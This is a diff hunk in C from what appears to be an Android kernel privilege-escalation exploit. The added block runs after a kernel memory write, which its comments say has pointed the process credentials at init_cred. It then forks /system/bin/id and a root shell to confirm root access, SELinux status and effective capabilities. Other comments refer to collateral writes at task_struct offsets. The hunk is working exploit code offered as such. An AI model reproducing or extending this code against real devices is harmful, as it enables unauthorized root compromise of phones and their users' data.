@@ -2070,6 +2070,36 @@ int main(int argc, char **argv)
     }
 
     mark("after-write");
+    if (g_probe == 97) {
+        /* Both real_cred and cred now point at init_cred. Avoid the inherited
+         * setresgid/setresuid cleanup (which panics with the collateral gid)
+         * and prove the root credential by forking directly from this process. */
+        pid_t ch;
+        int st = 0;
+        char rb[128];
+        mark("root-cred-pair-active");
+        ch = fork();
+        if (ch == 0) {
+            execl("/system/bin/id", "id", (char *)0);
+            _exit(127);
+        }
+        if (ch > 0) waitpid(ch, &st, 0);
+        snprintf(rb, sizeof(rb), "root-id-child=%d status=0x%x", (int)ch, st);
+        mark(rb);
+        mark("root-shell-start");
+        ch = fork();
+        if (ch == 0) {
+            execl("/system/bin/sh", "sh", "-c",
+                  "id; echo ROOT_SHELL_OK; getenforce; grep -E 'Uid|Gid|CapEff' /proc/self/status",
+                  (char *)0);
+            _exit(127);
+        }
+        if (ch > 0) waitpid(ch, &st, 0);
+        snprintf(rb, sizeof(rb), "root-shell-child=%d status=0x%x", (int)ch, st);
+        mark(rb);
+        mark("root-shell-done");
+        for (;;) pause();
+    }
     {
         /* probe modes do not touch cred: show the process name so that a
          * collateral write into task_struct+0x7f0 (comm) is visible */
